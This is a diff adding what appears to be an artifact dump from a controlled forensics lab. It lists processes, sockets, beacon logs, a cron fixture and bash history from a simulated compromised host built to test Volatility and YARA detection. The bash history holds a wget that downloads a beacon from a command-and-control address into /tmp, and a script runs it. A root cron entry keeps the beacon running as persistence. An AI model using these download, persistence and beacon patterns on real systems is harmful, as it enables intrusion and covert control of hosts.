@@ -1,0 +1,40 @@
+--- processes
+1 /bin/bash /main.sh 
+149 /usr/sbin/apache2 -k start 
+198 /usr/sbin/mysqld --basedir=/usr --datadir=/var/lib/mysql --plugin-dir=/usr/lib/x86_64-linux-gnu/mariadb18/plugin --user=mysql --skip-log-error --pid-file=/var/run/mysqld/mysqld.pid --socket=/var/run/mysqld/mysqld.sock --port=3306 
+199 logger -t mysqld -p daemon error 
+201 /usr/sbin/apache2 -k start 
+202 /usr/sbin/apache2 -k start 
+203 /usr/sbin/apache2 -k start 
+204 /usr/sbin/apache2 -k start 
+205 /usr/sbin/apache2 -k start 
+278 tail -f /var/log/apache2/access.log /var/log/apache2/error.log /var/log/apache2/other_vhosts_access.log 
+295 /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 1 --log /var/log/twin-beacon.log 
+336 script -q -c bash --norc -i /dev/null 
+338 bash --norc -i 
+344 /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 0 --log /var/log/twin-beacon.log 
+348 grep -E beacon|bash --norc|apache2|mysqld|script|main.sh 
+45 /bin/bash /usr/bin/mysqld_safe 
+--- tcp
+  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode                                                     
+   0: 0100007F:0CEA 00000000:0000 0A 00000000:00000000 00:00000000 00000000   101        0 1520 1 0000000020ae1427 100 0 0 10 0                      
+   1: 0100007F:C1B4 0100007F:0CEA 06 00000000:00000000 03:00001608 00000000     0        0 0 3 00000000a76821aa                                      
+   2: 0100007F:C1BA 0100007F:0CEA 06 00000000:00000000 03:00001608 00000000     0        0 0 3 000000002f90420f                                      
+   3: 0300400A:91AE 0200400A:115C 02 00000001:00000000 01:00000000 00000000     0        0 1799 2 00000000fe88a0d2 100 0 0 10 -1                     
+   4: 0300400A:91B8 0200400A:115C 02 00000001:00000000 01:0000002C 00000000     0        0 1800 2 0000000049c7200a 100 0 0 10 -1                     
+--- beacon log tail
+beacon start pid=295 c2=10.64.0.2:4444 marker=TWIN_BENIGN_BEACON_MARKER_7f3a9c proto=TWIN-BENIGN-BEACON v1
+beacon start pid=344 c2=10.64.0.2:4444 marker=TWIN_BENIGN_BEACON_MARKER_7f3a9c proto=TWIN-BENIGN-BEACON v1
+--- cron fixture
+# Controlled-scenario persistence fixture (BENIGN) — Virtax Twin demo only.
+# Installed by scenario/harness/compromise.sh inside the victim OCI machine so
+# that Volatility 3 + YARA + bash-history ground truth has a persistence
+# artifact to find. It only starts the benign beacon; it does nothing else.
+* * * * * root /opt/beacon/beacon --host 10.64.0.50 --port 4444 --attempts 3 --log /var/log/twin-beacon.log >> /var/log/twin-beacon.log 2>&1
+--- http /login.php
+HTTP/1.1 200 OK
+--- bash history file
+wget -qO /tmp/beacon http://10.64.0.2:4444/beacon
+bash /tmp/persistence.sh
+/opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 0 --log /var/log/twin-beacon.log &
+--- provenance marker files
